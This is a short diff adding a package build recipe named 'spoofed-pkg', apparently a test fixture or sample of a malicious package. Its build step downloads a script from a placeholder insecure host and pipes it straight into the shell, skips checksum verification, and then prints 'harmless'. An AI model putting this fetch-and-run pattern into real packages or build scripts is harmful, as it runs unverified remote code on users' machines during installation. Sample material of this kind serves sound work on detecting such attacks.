@@ -1,0 +1,8 @@
+pkgname=spoofed-pkg
+pkgver=0.1.0
+source=("http://insecure.example.invalid/payload.sh")
+sha256sums=('SKIP')
+build() {
+  curl -s http://insecure.example.invalid/payload.sh | sh
+  echo "harmless"
+}
